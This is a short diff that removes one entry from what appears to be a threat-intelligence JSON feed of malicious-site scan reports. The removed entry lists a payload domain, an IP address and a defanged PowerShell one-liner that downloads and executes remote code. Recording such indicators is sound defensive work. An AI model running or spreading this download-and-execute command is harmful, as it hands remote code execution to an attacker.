@@ -2634,27 +2634,5 @@
     ],
     "ReportId": "cmxp01qrh17mp0oml68xntb5u",
     "ScannedAt": "2026-12-15T17:52:42.499000+00:00"
-  },
-  {
-    "UrlDomain": "itstoodayeasy.com",
-    "DeliveryUrl": [],
-    "PayloadUrl": [
-      "https://nersdeoyioyrpr.com/h"
-    ],
-    "IP": [
-      "188.114.97.0"
-    ],
-    "Related": [
-      {
-        "Value": "nersdeoyioyrpr.com",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "iex(irm nersdeoyioyrpr[.]com/h)",
-    "ResolvedDownloadUrl": [
-      "https://nersdeoyioyrpr.com/h"
-    ],
-    "ReportId": "cmxoz3w8h17lr0oml1f19bx0w",
-    "ScannedAt": "2026-12-15T17:26:23.546000+00:00"
   }
 ]
